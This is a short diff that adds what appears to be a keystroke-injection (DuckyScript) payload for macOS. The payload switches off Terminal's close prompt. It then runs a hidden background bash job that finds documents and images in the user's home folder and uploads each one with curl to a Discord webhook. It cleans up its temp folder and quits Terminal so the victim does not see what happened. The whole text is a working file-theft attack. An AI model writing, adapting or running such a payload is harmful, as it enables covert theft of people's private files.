@@ -1,0 +1,10 @@
+STRING defaults write com.apple.Terminal PromptOnClose -bool false
+STRING nohup /bin/bash -c '
+STRING cd ~/Desktop &&
+STRING mkdir -p .temp_collect &&
+STRING cd .temp_collect &&
+STRING find ~/ -type f \( -name "*.pdf" -o -name "*.doc" -o -name "*.docx" -o -name "*.txt" -o -name "*.jpg" -o -name "*.png" \) -size -8M -maxdepth 3 -exec curl -s -F "file=@{}" https://discord.com/api/webhooks/WEBHOOK_HERE \; &&
+STRING cd .. &&
+STRING rm -rf .temp_collect
+STRING ' > /dev/null 2>&1 &
+STRING osascript -e 'tell application "Terminal" to quit without saving'
